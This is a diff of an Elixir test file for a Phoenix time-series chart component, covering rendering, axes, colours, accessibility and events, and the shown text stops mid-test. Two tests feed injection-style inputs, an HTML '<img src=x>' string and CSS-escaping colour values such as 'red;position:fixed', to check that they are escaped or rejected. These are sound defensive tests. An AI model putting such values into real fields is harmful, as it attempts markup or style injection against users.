@@ -1,915 +1,656 @@
 defmodule LanternUI.ChartsTest do
   use ExUnit.Case, async: true
 
-  import Phoenix.LiveViewTest
+  use Phoenix.Component
+  import ExUnit.CaptureLog
+  import LanternUI.Charts
+  import Phoenix.LiveViewTest, only: [render_component: 2]
+  alias LanternUI.Charts
 
-  defp area(series, opts \\ []) do
-    render_component(
-      &LanternUI.Charts.area_chart/1,
-      Keyword.merge([id: "c", series: series], opts)
-    )
+  @two [
+    %{id: "in", label: "In", points: [%{x: ~D[2026-12-01], y: 30}, %{x: ~D[2026-12-02], y: 40}]},
+    %{id: "out", label: "Out", points: [%{x: ~D[2026-12-01], y: 10}, %{x: ~D[2026-12-02], y: 20}]}
+  ]
+
+  defp chart(attrs), do: render(&Charts.time_series_chart/1, attrs)
+  defp render(component, attrs), do: component |> render_component(attrs) |> parse()
+  defp parse(html), do: Floki.parse_fragment!(html)
+
+  defp part(name), do: ".lui-time-series-chart__#{name}"
+  defp text(doc, selector), do: for(node <- Floki.find(doc, selector), do: trimmed(node))
+  defp trimmed(node), do: node |> Floki.text(sep: " ") |> String.split() |> Enum.join(" ")
+  defp at(doc, selector, name), do: Floki.attribute(doc, selector, name)
+  defp plot(doc, name), do: doc |> at("[data-part=plot]", name) |> List.first()
+  defp numbers(texts), do: for(text <- texts, do: text |> Float.parse() |> elem(0))
+
+  defp style(doc, selector, name) do
+    for style <- at(doc, selector, "style"),
+        [_, value] = Regex.run(~r/(?:^|;)#{name}:([^;]+)/, style),
+        do: value
   end
 
-  # The value axis labels: the right-anchored text that is a number (the last
-  # date label is right-anchored too).
-  defp y_labels(html) do
-    ~r/text-anchor="end"[^>]*>\s*([^<]*?)\s*</
-    |> Regex.scan(html, capture: :all_but_first)
-    |> List.flatten()
-    |> Enum.filter(&(&1 =~ ~r/^-?[\d.]+$/))
+  defp category(values) do
+    points = for {y, i} <- Enum.with_index(values), do: %{x: "Name #{i}", y: y}
+    [%{label: "Value", points: points}]
   end
 
-  describe "area_chart/1" do
-    test "renders an svg and embeds the point list for sparse series" do
-      html =
-        area([
-          %{date: "2024-01-01", value: 10.0},
-          %{date: "2024-02-01", value: 12.5},
-          %{date: "2024-03-01", value: 9.0}
-        ])
-
-      assert html =~ "<svg"
-      assert html =~ "<path"
-      assert html =~ "data-points"
-      assert html =~ "phx-hook=\"ChartHover\""
-    end
-
-    test "dense series still renders a path and points" do
-      series =
-        for i <- 0..119 do
-          %{
-            date: Date.to_iso8601(Date.add(~D[2023-01-01], i * 3)),
-            value: 10.0 + :math.sin(i / 5) * 3
-          }
-        end
-
-      html = area(series)
-      assert html =~ "<path"
-      assert html =~ "data-points"
-    end
-
-    test "empty series renders the empty state, no svg" do
-      html = area([])
-      assert html =~ "No data"
-      refute html =~ "<svg"
-    end
-
-    # A count per month is never negative and never a fraction; the axis used
-    # to read -1, -0.5, 0, 0.5, 1 under a year of zeros.
-    test "a series of zero counts gets a 0-based axis in whole numbers" do
-      html = area(for m <- 1..12, do: %{date: Date.new!(2024, m, 1), value: 0})
-
-      assert y_labels(html) == ["0", "1"]
-    end
-
-    test "positive counts start the axis at zero, not at their minimum" do
-      html = area([%{date: "2024-01-01", value: 4}, %{date: "2024-02-01", value: 6}])
-
-      assert hd(y_labels(html)) == "0"
-      refute Enum.any?(y_labels(html), &String.contains?(&1, "."))
-    end
-
-    test "currency formatting reaches the labels" do
-      html =
-        area(
-          [%{date: "2024-01-01", value: 10.0}, %{date: "2024-02-01", value: 20.0}],
-          value_format: :currency
-        )
-
-      assert html =~ "$"
-    end
-
-    test "daily prices break across missing dates, use straight segments and a fitted axis" do
-      html =
-        area(
-          [
-            %{date: "2026-08-12", value: 43.62},
-            %{date: "2026-08-13", value: 43.62},
-            %{date: "2026-11-02", value: 40.0},
-            %{date: "2026-11-03", value: 43.4}
-          ],
-          smooth: false,
-          gap_after_days: 7,
-          zero_baseline: false
-        )
-
-      [line] = Regex.run(~r/<path\s+d="([^"]+)"\s+fill="none"/, html, capture: :all_but_first)
-      assert length(Regex.scan(~r/M\d/, line)) == 2
-      refute line =~ "C"
-      assert hd(y_labels(html)) != "0"
-    end
-
-    test "date ticks use the whole range even when observations cluster at its ends" do
-      html =
-        area([
-          %{date: "2026-08-13", value: 42},
-          %{date: "2026-11-02", value: 40},
-          %{date: "2026-11-03", value: 43},
-          %{date: "2026-11-04", value: 43},
-          %{date: "2026-11-05", value: 43}
-        ])
-
-      labels =
-        html
-        |> Floki.parse_fragment!()
-        |> Floki.find("text")
-        |> Enum.map(&(Floki.text(&1) |> String.trim()))
-        |> Enum.filter(&Regex.match?(~r/^[A-Z][a-z]{2} /, &1))
-
-      assert length(labels) == length(Enum.uniq(labels))
-      assert length(labels) >= 2
-    end
+  defp by_day(count) do
+    points = for i <- 0..(count - 1), do: %{x: Date.add(~D[2026-01-01], i), y: i}
+    [%{label: "Value", points: points}]
   end
 
-  describe "sparkline/1" do
-    test "renders an svg path" do
-      html = render_component(&LanternUI.Charts.sparkline/1, id: "s", series: [1, 2, 3, 2, 4])
-      assert html =~ "<svg"
-      assert html =~ "<path"
+  describe "time_series_chart draws" do
+    test "a line for each series by default, from the first x to the last" do
+      doc = chart(series: @two)
+
+      assert at(doc, "#{part("series")} > svg", "x") == ["0.0%", "0.0%"]
+      assert at(doc, "#{part("series")} > svg", "width") == ["100.0%", "100.0%"]
+      # The axis goes from 0 to 40, and y goes down.
+      assert [first, second] = at(doc, part("line"), "d")
+      assert first == "M-200 10000V2500H0L10000 0H10200V10000"
+      assert second == "M-200 10000V7500H0L10000 5000H10200V10000"
+      assert text(doc, part("y-tick")) == ~w(0 10 20 30 40)
+      assert at(doc, "div", "data-type") == ["line"]
     end
 
-    test "empty series renders nothing" do
-      html = render_component(&LanternUI.Charts.sparkline/1, id: "s", series: [])
-      refute html =~ "<svg"
-    end
-  end
-
-  describe "bar_chart/1" do
-    test "renders bars and labels" do
-      html =
-        render_component(&LanternUI.Charts.bar_chart/1,
-          id: "b",
-          series: [%{label: "Q1", value: 42}, %{label: "Q2", value: 31}]
-        )
-
-      assert html =~ "<rect"
-      assert html =~ "Q1"
+    test "an area as the same shape, which the type fills" do
+      d = &(chart(series: @two, type: &1) |> at(part("line"), "d"))
+      assert d.("area") == d.("line")
+      assert chart(series: @two, type: "area") |> at("div", "data-type") == ["area"]
     end
 
-    test "empty series renders the empty state" do
-      html = render_component(&LanternUI.Charts.bar_chart/1, id: "b", series: [])
-      assert html =~ "No data"
-    end
-
-    test "a category with an href becomes a live link over the whole column" do
-      html =
-        render_component(&LanternUI.Charts.bar_chart/1,
-          id: "b",
-          series: [
-            %{label: "Open", value: 12, href: "/orders?status=open"},
-            %{label: "Shipped", value: 0, href: "/orders?status=shipped"}
-          ]
-        )
-
-      assert html =~ ~s(href="/orders?status=open")
-      assert html =~ ~s(data-phx-link="redirect")
-      assert html =~ ~s(aria-label="Open: 12")
-      # The category sitting at zero draws no bar, so its column is the only
-      # thing there is to click.
-      assert html =~ ~s(aria-label="Shipped: 0")
-      assert html =~ ~s(fill="transparent")
-    end
-
-    test "a category without an href is drawn as a plain bar" do
-      html =
-        render_component(&LanternUI.Charts.bar_chart/1,
-          id: "b",
-          series: [%{label: "Q1", value: 42}]
-        )
-
-      refute html =~ "lui-bar-link"
-      refute html =~ "<a"
-    end
-  end
-
-  describe "line_chart/1" do
-    test "renders multi-series lines, legend, and the embedded point list" do
+    test "layers on each other for a stacked area, on both sides of zero" do
       series = [
-        %{
-          label: "web-1",
-          color: "var(--color-primary)",
-          points: [{~U[2024-01-01 00:00:00Z], 0.2}, {~U[2024-01-01 00:05:00Z], 0.4}]
-        },
-        %{
-          label: "web-2",
-          points: [{~U[2024-01-01 00:00:00Z], 0.1}, {~U[2024-01-01 00:05:00Z], 0.3}]
-        }
+        %{label: "A", points: [%{x: 1, y: 10}, %{x: 2, y: 20}]},
+        %{label: "B", points: [%{x: 1, y: 10}, %{x: 2, y: 20}]},
+        %{label: "C", points: [%{x: 1, y: -40}, %{x: 2, y: -40}]}
       ]
 
-      html = render_component(&LanternUI.Charts.line_chart/1, id: "l", series: series)
-      assert html =~ "<svg"
-      assert html =~ "phx-hook=\"LineHover\""
-      assert html =~ "data-series"
-      assert html =~ "web-1"
-      assert html =~ "web-2"
-      assert html =~ "var(--color-primary)"
+      doc = chart(series: series, type: "stacked_area", grid: false)
+      # From -40 to 40: zero is in the middle, and B starts where A ends.
+      assert at(doc, part("area"), "d") == [
+               "M0 3750L10000 2500L10000 5000L0 5000Z",
+               "M0 2500L10000 0L10000 2500L0 3750Z",
+               "M0 10000L10000 10000L10000 5000L0 5000Z"
+             ]
     end
 
-    test "accepts %{time, value} maps and ISO-8601 strings" do
-      series = [
-        %{
-          label: "a",
-          points: [
-            %{time: "2024-01-01T00:00:00Z", value: 1},
-            %{time: "2024-01-01T01:00:00Z", value: 2}
-          ]
-        }
-      ]
-
-      html = render_component(&LanternUI.Charts.line_chart/1, id: "l", series: series)
-      assert html =~ "<path"
-      assert html =~ "data-series"
+    test "only points, without a line" do
+      doc = chart(series: @two, type: "points")
+      assert Floki.find(doc, "path") == []
+      assert at(doc, part("point"), "cx") == ["0.0%", "100.0%", "0.0%", "100.0%"]
+      assert at(doc, part("point"), "cy") == ["25.0%", "0.0%", "75.0%", "50.0%"]
     end
 
-    test "empty series renders the empty state, no svg" do
-      html = render_component(&LanternUI.Charts.line_chart/1, id: "l", series: [])
-      assert html =~ "No data"
-      refute html =~ "<svg"
+    test "bars side by side, and on each other when stacked" do
+      doc = chart(series: @two, type: "bar")
+      [a1, a2, b1, b2] = doc |> at("rect", "x") |> numbers()
+      [width | _] = doc |> at("rect", "width") |> numbers()
+      assert a1 + width < b1 and b1 + width < a2 and a2 + width < b2
+      assert at(doc, "rect", "height") == ["75.0%", "100.0%", "25.0%", "50.0%"]
+
+      doc = chart(series: @two, type: "stacked_bar")
+      assert [x1, x2, x1, x2] = at(doc, "rect", "x")
+      # The axis goes to 60: Out starts at 30 of In.
+      assert at(doc, "rect", "y") == ["50.0%", "33.33%", "33.33%", "0.0%"]
+    end
+
+    test "horizontal bars from the left, with the names beside them" do
+      doc = chart(series: category([10, 20]), type: "bar", orientation: "horizontal")
+      assert at(doc, "rect", "x") == ["0.0%", "0.0%"]
+      assert at(doc, "rect", "width") == ["50.0%", "100.0%"]
+      assert text(doc, part("y-tick")) == ["Name 0", "Name 1"]
+      assert ["0" | _] = text(doc, part("x-tick"))
+      assert plot(doc, "aria-orientation") == "vertical"
+    end
+
+    test "the orientation of bars only" do
+      doc = chart(series: @two, orientation: "horizontal")
+      assert text(doc, part("y-tick")) == ~w(0 10 20 30 40)
+      assert plot(doc, "aria-orientation") == nil
+    end
+
+    test "curves that go through every point" do
+      points = for {x, y} <- [{0, 0}, {1, 10}, {2, 10}, {3, 0}], do: %{x: x, y: y}
+      d = &(chart(series: [%{points: points}], curve: &1) |> at(part("line"), "d") |> hd())
+
+      assert d.("linear") =~ "L3333 0L6667 0"
+      assert d.("step") =~ "H1667V0H3333"
+      for curve <- ~w(monotone cardinal), do: assert(d.(curve) =~ ~r/C[\d ]+3333 0C/)
+      # The flat top stays flat, where a cardinal curve bulges.
+      assert d.("monotone") =~ "C4444 0 5556 0 6667 0"
+      refute d.("cardinal") =~ "C4444 0 5556 0 6667 0"
     end
   end
 
-  describe "time_series_chart/1" do
-    test "legacy chart functions keep their established SVG signatures" do
-      area_html = area([%{date: "2024-01-01", value: 2}, %{date: "2024-01-02", value: 4}])
+  describe "gaps" do
+    test "a nil breaks the line, and a missing x does not" do
+      points = &for {x, y} <- &1, do: %{x: x, y: y}
+      other = %{label: "All", points: points.(for x <- 1..5, do: {x, 1})}
+      broken = %{label: "Broken", points: points.([{1, 1}, {2, 1}, {3, nil}, {4, 1}, {5, 1}])}
+      sparse = %{label: "Sparse", points: points.([{1, 1}, {2, 1}, {4, 1}, {5, 1}])}
 
-      sparkline_html =
-        render_component(&LanternUI.Charts.sparkline/1, id: "legacy-spark", series: [1, 2, 3])
-
-      bar_html =
-        render_component(&LanternUI.Charts.bar_chart/1,
-          id: "legacy-bar",
-          series: [%{label: "A", value: 2}, %{label: "B", value: 4}]
-        )
-
-      line_html =
-        render_component(&LanternUI.Charts.line_chart/1,
-          id: "legacy-line",
-          series: [
-            %{
-              label: "A",
-              color: "var(--lantern-primary)",
-              points: [{~U[2024-01-01 00:00:00Z], 2}, {~U[2024-01-02 00:00:00Z], 4}]
-            }
-          ]
-        )
-
-      assert area_html =~ ~s(id="c-hover" phx-hook="ChartHover")
-      assert area_html =~ ~s(id="c-grad")
-      assert area_html =~ ~s(stroke-width="1.5")
-      assert sparkline_html =~ ~s(id="legacy-spark")
-      assert sparkline_html =~ ~s(viewBox="0 0 160 40")
-      assert sparkline_html =~ ~s(stroke-width="1.75")
-      assert bar_html =~ ~s(aria-label="Bar chart")
-      assert bar_html =~ "<rect"
-      assert line_html =~ ~s(id="legacy-line-hover" phx-hook="LineHover")
-      assert line_html =~ "var(--lantern-primary)"
-      assert line_html =~ ~s(stroke-width="1.75")
+      doc = chart(series: [other, broken, sparse])
+      runs = for g <- Floki.find(doc, part("series")), do: g |> Floki.find("path") |> length()
+      assert runs == [1, 2, 1]
+      assert text(doc, "tbody tr:nth-child(3)") == ["3 1 — —"]
+      assert [_, broken, sparse] = at(doc, "[data-part=row]", "data-ends")
+      assert ["0", "0", "", "0", "0"] = String.split(broken, ",")
+      assert broken == sparse
     end
 
-    test "variant: :hero is full-bleed with a gradient fill and no grid, axes or legend" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "hero",
-          variant: :hero,
-          type: :area,
-          curve: :monotone,
-          width: 600,
-          height: 300,
-          series: [
-            %{
-              id: :value,
-              label: "Collection",
-              color: "var(--lantern-success)",
-              points: [%{x: ~D[2026-01-01], y: 100}, %{x: ~D[2026-02-01], y: 160}]
-            }
-          ]
-        )
-
-      assert html =~ "lui-time-series-chart--hero"
-      assert html =~ ~s(id="hero-hero-grad-0")
-      assert html =~ "fill:url(#hero-hero-grad-0)"
-      refute html =~ "lui-time-series-chart__grid"
-      refute html =~ "lui-time-series-chart__y-tick"
-      refute html =~ "lui-time-series-chart__legend-item"
-      # Full bleed: the plot spans the whole viewBox and the crosshair starts at x=0.
-      assert html =~ ~s(data-plot-left="0")
-      assert html =~ ~s(data-plot-right="600")
+    test "one value alone is a dot, because a line needs two" do
+      doc = chart(series: [%{points: [%{x: 1, y: 1}, %{x: 2, y: nil}, %{x: 3, y: 5}]}])
+      assert Floki.find(doc, "path") == []
+      assert at(doc, part("point"), "cx") == ["0.0%", "100.0%"]
     end
 
-    test "hero draws no zero rule for a non-negative series and bridges a series' gaps" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "hero-gap",
-          variant: :hero,
-          type: :area,
-          series: [
-            %{
-              id: :a,
-              label: "a",
-              points: [
-                %{x: ~D[2026-01-01], y: 1},
-                %{x: ~D[2026-01-02], y: 2},
-                %{x: ~D[2026-01-03], y: 3}
-              ]
-            },
-            %{
-              id: :b,
-              label: "b",
-              points: [%{x: ~D[2026-01-01], y: 5}, %{x: ~D[2026-01-03], y: 6}]
-            }
-          ]
-        )
+    test "zero is a value" do
+      doc = chart(series: [%{points: [%{x: 1, y: 0}, %{x: 2, y: 0}]}])
+      assert [_] = Floki.find(doc, "path")
+      assert Floki.find(doc, part("empty")) == []
+    end
+  end
 
-      refute html =~ "lui-time-series-chart__zero"
-      # Series b skips Jan 2 but is still one line, not two glyphs.
-      refute html =~ ~s(class="lui-time-series-chart__point")
+  describe "axes" do
+    test "every label is in the middle of its bar" do
+      for count <- [2, 7, 12] do
+        doc = chart(series: category(List.duplicate(5, count)), type: "bar")
+        lefts = doc |> at("rect", "x") |> numbers()
+        widths = doc |> at("rect", "width") |> numbers()
+        labels = doc |> style(part("x-tick"), "left") |> numbers()
+
+        assert length(labels) == count
+
+        for {label, left, width} <- Enum.zip([labels, lefts, widths]),
+            do: assert_in_delta(label, left + width / 2, 0.02)
+      end
     end
 
-    test "hero domain pads the range, floors at zero and runs off below the series" do
-      # 100..160: pad 8.4 → lo 91.6, hi 168.4, span 76.8 → floor 91.6 - 42.24 = 49.36.
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "hero-domain",
-          variant: :hero,
-          type: :area,
-          width: 600,
-          height: 300,
-          series: [
-            %{
-              id: :v,
-              label: "v",
-              points: [%{x: ~D[2026-01-01], y: 100}, %{x: ~D[2026-02-01], y: 160}]
-            }
-          ]
-        )
-
-      # The first point (y=100) maps to 8 + (1 - (100 - 49.36) / 119.04) * 292 ≈ 175.8;
-      # the last (y=160) to ≈ 28.6 — neither touches the top inset nor the bottom.
-      assert html =~ "175.8"
-      assert html =~ "28.6"
+    test "and in the middle of a group of bars" do
+      doc = chart(series: @two, type: "bar")
+      [a1, a2, b1, b2] = doc |> at("rect", "x") |> numbers()
+      [width | _] = doc |> at("rect", "width") |> numbers()
+      [first, second] = doc |> style(part("x-tick"), "left") |> numbers()
+      assert_in_delta first, (a1 + b1 + width) / 2, 0.02
+      assert_in_delta second, (a2 + b2 + width) / 2, 0.02
     end
 
-    test "renders the additive series-first contract with a signed zero axis" do
+    test "labels of many bars keep an even distance" do
+      doc = chart(series: by_day(30), type: "bar")
+      labels = doc |> style(part("x-tick"), "left") |> numbers()
+      steps = for {a, b} <- Enum.zip(labels, tl(labels)), do: Float.round(b - a, 1)
+      assert length(labels) in 4..6
+      assert [_] = Enum.uniq(steps)
+    end
+
+    test "a time axis has round steps, whatever the points are" do
+      doc = chart(series: by_day(365))
+      labels = text(doc, part("x-tick"))
+      assert hd(labels) == "Jan 2026"
+      assert length(labels) in 4..6
+
+      times = for i <- [0, 3, 58], do: %{x: DateTime.add(~U[2026-12-01 14:01:00Z], i * 60), y: i}
+      assert ["14:15", "14:30", "14:45"] = text(chart(series: [%{points: times}]), part("x-tick"))
+    end
+
+    test "start at zero, or fit the values with baseline auto" do
+      series = [%{points: [%{x: 1, y: 101}, %{x: 2, y: 104}]}]
+      assert ["0" | _] = text(chart(series: series), part("y-tick"))
+      fitted = text(chart(series: series, baseline: "auto"), part("y-tick"))
+      assert hd(fitted) == "101"
+      assert Floki.find(chart(series: series, baseline: "auto"), part("zero")) == []
+    end
+
+    test "all ticks have the same decimals" do
+      points = [%{x: 1, y: 0.2}, %{x: 2, y: 1.1}]
+
+      assert ~w(0.0 0.2 0.4 0.6 0.8 1.0 1.2) =
+               text(chart(series: [%{points: points}]), part("y-tick"))
+    end
+
+    test "grid and axes can go" do
+      doc = chart(series: @two)
+      assert Floki.find(doc, "#{part("grid")} line") != []
+
+      assert Floki.find(chart(series: @two, grid: false), part("grid")) == []
+      assert Floki.find(chart(series: @two, axes: false), part("labels")) == []
+    end
+
+    test "values take the format" do
+      cells = &(chart(series: category([1234.5, -2]), value_format: &1) |> text("td"))
+      assert cells.(:number) == ["1,234.50", "-2"]
+      assert cells.(:currency) == ["$1,234.50", "-$2.00"]
+      assert cells.(&"#{&1} kg") == ["1234.5 kg", "-2 kg"]
+
+      doc = chart(series: category([1000, 2000]), value_format: :currency)
+      assert text(doc, part("y-tick")) == ["$0", "$500", "$1,000", "$1,500", "$2,000"]
+    end
+
+    test "a small value is not rounded to nothing" do
+      assert text(chart(series: category([0.0034])), "td") == ["0.0034"]
+    end
+  end
+
+  describe "colors and the legend" do
+    test "a series has one color in the marks, the legend and the tooltip" do
+      for type <- ~w(line area stacked_area bar stacked_bar points) do
+        doc = chart(series: @two, type: type)
+        expected = ["var(--lantern-chart-1)", "var(--lantern-chart-2)"]
+
+        for selector <- [part("series"), "#{part("legend")} i", "[data-part=row] i"],
+            do: assert(style(doc, selector, "--lui-series-color") == expected)
+      end
+    end
+
+    test "falling values do not change it" do
+      falling = [%{label: "Price", points: [%{x: 1, y: 9}, %{x: 2, y: -3}]}]
+      doc = chart(series: falling, type: "area")
+      assert style(doc, part("series"), "--lui-series-color") == ["var(--lantern-chart-1)"]
+    end
+
+    test "hiding a series keeps the color of the others" do
+      doc = chart(series: @two, visible_series: ["out"])
+      assert style(doc, part("series"), "--lui-series-color") == ["var(--lantern-chart-2)"]
+      assert text(doc, "thead th") == ["Date", "Out"]
+      assert chart(series: @two, visible_series: []) |> text(part("empty")) == ["No data"]
+    end
+
+    test "one series needs no legend" do
+      assert text(chart(series: @two), part("legend-item")) == ["In", "Out"]
+      assert Floki.find(chart(series: [hd(@two)]), part("legend")) == []
+    end
+
+    test "a color of the caller cannot leave its declaration" do
+      color = fn color ->
+        [series] = category([1, 2])
+        doc = chart(series: [Map.put(series, :color, color)])
+        doc |> style(part("series"), "--lui-series-color") |> hd()
+      end
+
+      for good <- ["var(--brand)", "#f00", "oklch(0.7 0.1 20 / 50%)", "rebeccapurple"],
+          do: assert(color.(good) == good)
+
+      for bad <- ["red;position:fixed", "url(//x)", "URL(x)", "red\n;", "{", 5],
+          do: assert(color.(bad) == "var(--lantern-chart-1)")
+    end
+  end
+
+  describe "around the series" do
+    test "a comparison is dashed at the same x, and named" do
+      before = [%{id: "in", label: "In, before", points: [%{x: ~D[2026-12-01], y: 80}]}]
+      doc = chart(series: @two, comparison: before, type: "bar")
+      assert [_] = Floki.find(doc, part("comparison"))
+      assert text(doc, part("legend-item")) == ["In", "Out", "In, before"]
+      assert at(doc, "#{part("legend")} i", "data-comparison") == ["data-comparison"]
+      # The axis reaches it, and its missing day adds no x.
+      assert "80" in text(doc, part("y-tick"))
+      assert length(Floki.find(doc, "tbody tr")) == 2
+    end
+
+    test "a reference line has its value on the axis, in the table, and by name" do
+      doc = chart(series: @two, reference_lines: [%{label: "Target", value: 80}])
+      assert "80" in text(doc, part("y-tick"))
+      assert at(doc, "#{part("reference")} line", "y1") == ["0.0%"]
+      assert text(doc, part("note")) == ["Target: 80"]
+      assert text(doc, "tfoot tr") == ["Target 80"]
+
+      doc =
+        chart(
+          series: @two,
+          type: "bar",
+          orientation: "horizontal",
+          reference_lines: [%{label: "T", value: 20}]
+        )
+
+      assert at(doc, "#{part("reference")} line", "x1") == ["50.0%"]
+    end
+
+    test "an annotation is at its x, also between two points" do
+      points = [%{x: ~D[2026-12-01], y: 1}, %{x: ~D[2026-12-05], y: 2}]
+      note = %{label: "Release", x: ~D[2026-12-02]}
+      outside = %{label: "Later", x: ~D[2027-01-01]}
+      doc = chart(series: [%{points: points}], annotations: [note, outside])
+      assert at(doc, "#{part("annotation")} line", "x1") == ["25.0%"]
+      assert text(doc, part("note")) == ["Release"]
+
+      doc = chart(series: category([1, 2]), annotations: [%{label: "Here", x: "Name 1"}])
+      assert at(doc, "#{part("annotation")} line", "x1") == ["75.0%"]
+    end
+
+    test "glyphs puts a dot on every point" do
+      assert Floki.find(chart(series: @two), part("point")) == []
+      assert length(Floki.find(chart(series: @two, glyphs: true), part("point"))) == 4
+    end
+
+    test "a hero has no axes, grid or legend, and a gradient of its own" do
+      doc = chart(id: "top", series: @two, type: "area", variant: "hero")
+      for name <- ~w(labels grid legend), do: assert(Floki.find(doc, part(name)) == [])
+      assert at(doc, "linearGradient, lineargradient", "id") == ["top-fill-0", "top-fill-1"]
+
+      assert style(doc, part("line"), "--lui-chart-fill") == [
+               "url(#top-fill-0)",
+               "url(#top-fill-1)"
+             ]
+
+      assert [class] = at(doc, "#top", "class")
+      assert class =~ "lui-time-series-chart--hero"
+    end
+
+    test "height, class and other attributes reach the element" do
+      doc = chart(id: "c", series: @two, height: 90, class: "wide", rest: %{"data-x": "1"})
+      assert style(doc, "#c", "--lui-chart-height") == ["90px"]
+      assert at(doc, "#c", "class") == ["lui-time-series-chart wide"]
+      assert at(doc, "#c", "data-x") == ["1"]
+    end
+
+    test "without data it says so" do
+      nothing = [%{label: "A", points: [%{x: 1, y: nil}]}]
+
+      for series <- [[], nil, nothing] do
+        doc = chart(series: series, empty_message: "No sales yet", data_table: "disclosure")
+        assert text(doc, part("empty")) == ["No sales yet"]
+        assert Floki.find(doc, "svg, table, details, [tabindex]") == []
+      end
+    end
+  end
+
+  describe "without a picture" do
+    test "the plot is one tab stop that says the values" do
+      doc = chart(series: @two, aria_label: "Traffic")
+      assert [_] = Floki.find(doc, "[tabindex], button, a, summary")
+      assert plot(doc, "role") == "slider"
+      assert plot(doc, "aria-label") == "Traffic"
+      assert plot(doc, "aria-valuemax") == "2"
+      assert plot(doc, "aria-valuetext") == "Dec 1, 2026. In: 30, Out: 10"
+      assert plot(doc, "data-at") == "0,10000"
+      assert at(doc, "svg", "aria-hidden") |> hd() == "true"
+    end
+
+    test "a table has every value, hidden or under a button" do
+      doc = chart(series: @two, aria_label: "Traffic")
+      assert text(doc, ".lui-sr-only caption") == ["Traffic"]
+      assert text(doc, "tbody tr") == ["Dec 1, 2026 30 10", "Dec 2, 2026 40 20"]
+
+      doc = chart(series: @two, data_table: "disclosure")
+      assert text(doc, "details summary") == ["Show the values"]
+      assert Floki.find(doc, ".lui-sr-only") == []
+      assert length(Floki.find(doc, "details tbody tr")) == 2
+      assert text(chart(series: category([1])), "thead th") == ["Category", "Value"]
+    end
+
+    test "text of the caller is escaped" do
+      evil = "<img src=x>"
+
       html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "generic",
-          aria_label: "Portfolio value",
+        render_component(&Charts.time_series_chart/1,
           series: [
-            %{
-              id: :collection,
-              label: "Collection",
-              points: [%{x: ~D[2026-01-01], y: -4}, %{x: ~D[2026-03-01], y: 8}]
-            },
-            %{
-              id: :inventory,
-              label: "Inventory",
-              points: [
-                %{x: ~D[2026-01-01], y: 2},
-                %{x: ~D[2026-02-01], y: 3},
-                %{x: ~D[2026-03-01], y: 5}
-              ]
-            }
+            %{id: evil, label: evil, points: [%{x: evil, y: 1}]},
+            %{label: evil, points: []}
           ],
-          curve: :monotone
+          comparison: [%{label: evil, points: [%{x: evil, y: 1}]}],
+          reference_lines: [%{label: evil, value: 1}],
+          annotations: [%{label: evil, x: evil}],
+          value_format: fn _ -> evil end,
+          on_select: "x",
+          aria_label: evil
         )
 
-      assert html =~ ~s(id="generic")
-      assert html =~ ~s(aria-label="Portfolio value")
-      assert html =~ ~s(phx-hook="ChartInteraction")
-      refute html =~ "View chart data"
-      assert [_] = html |> Floki.parse_fragment!() |> Floki.find(".lui-sr-only > table")
-      assert html =~ "<caption>Portfolio value data table</caption>"
-      assert html =~ ~s(aria-live="polite")
-      assert html =~ "Collection"
-      assert html =~ "Inventory"
-      assert html =~ ~s(class="lui-time-series-chart__zero")
-      assert html =~ "C"
-      refute html =~ ~r/NaN|Infinity|nan|inf/
-      refute html =~ "data-select-event"
-      refute html =~ "lui-time-series-chart__reference"
-      refute html =~ "data-series-id="
+      refute html =~ "<img"
+    end
+  end
 
-      interaction =
-        html
-        |> Floki.parse_fragment!()
-        |> Floki.find("#generic")
-        |> Floki.attribute("data-interaction")
-        |> hd()
-        |> Jason.decode!()
+  describe "events" do
+    test "on_select and on_hover send the values as the caller wrote them" do
+      extra = [%{id: "in", label: "Before", points: [%{x: ~D[2026-12-01], y: 1}]}]
+      doc = chart(id: "c", series: @two, comparison: extra, on_select: "open", on_hover: "look")
+      assert at(doc, "#c", "data-on-select") == ["open"]
+      assert at(doc, "#c", "data-on-hover") == ["look"]
 
-      refute Map.has_key?(hd(interaction), "x_value")
-      refute Map.has_key?(hd(interaction), "raw_values")
+      assert doc |> at("#c", "data-points") |> hd() |> Jason.decode!() == %{
+               "series" => ["in", "out", "comparison:in:2"],
+               "points" => [["2026-12-01", 30, 10, 1], ["2026-12-02", 40, 20, nil]]
+             }
     end
 
-    test "selection event receives raw x and series values; reference lines reach the table" do
-      html =
-        render_component(&LanternUI.Charts.time_series_chart/1,
-          id: "selectable",
-          type: :bar,
-          select_event: "select_date",
-          hover_event: "hover_date",
-          reference_lines: [%{label: "Average", value: 12}],
-          series: [
-            %{
-              id: :sales,
-              label: "Sales",
-              points: [%{x: ~D[2026-01-01], y: 8}, %{x: ~D[2026-02-01], y: 16}]
-            },
-            %{id: :orders, label: "Orders", points: [%{x: ~D[2026-01-01], y: 2}]}
-          ]
-        )
+    test "nothing is sent to a chart without them" do
+      doc = chart(id: "c", series: @two)
 
-      assert html =~ ~s(data-select-event="select_date")
-      assert html =~ ~s(data-hover-event="hover_date")
-      assert html =~ ~s(data-series-id="[&quot;sales&quot;,&quot;orders&quot;]")
+      for name <- ~w(data-points data-on-select data-on-hover),
+          do: assert(at(doc, "#c", name) == [])
+    end
+  end
 
-      interaction =
-        html
-        |> Floki.parse_fragment!()
-        |> Floki.find("#selectable")
-        |> Floki.attribute("data-interaction")
-        |> hd()
-        |> Jason.decode!()
+  describe "what a caller may pass" do
+    test "dates, times, numbers, text and Decimal, with atom or string keys" do
+      labels = fn xs ->
+        points = for x <- xs, do: %{"x" => x, "y" => 1}
+        text(chart(series: [%{"label" => "A", "points" => points}]), "tbody th")
+      end
 
-      assert Enum.at(interaction, 0)["x_value"] == "2026-01-01"
-      assert Enum.at(interaction, 0)["raw_values"] == [8, 2]
-      assert Enum.at(interaction, 1)["raw_values"] == [16, nil]
-      assert html =~ "lui-time-series-chart__reference"
-      assert html =~ ~s(class="lui-time-series-chart__reference">)
-      assert html =~ ~s(<rect x="46" y="76.4" width="74" height="16")
-      assert html =~ ~s(width="74")
+      assert labels.([~D[2026-12-01], "2026-12-02"]) == ["Dec 1, 2026", "Dec 2, 2026"]
 
-      assert File.read!("priv/static/lantern_ui.css") =~
-               ".lui-time-series-chart__reference line { stroke: var(--lantern-accent); stroke-dasharray: 5 4;"
+      assert labels.([~U[2026-12-01 09:05:00Z], ~N[2026-12-01 10:00:00]]) == [
+               "Dec 1, 09:05",
+               "Dec 1, 10:00"
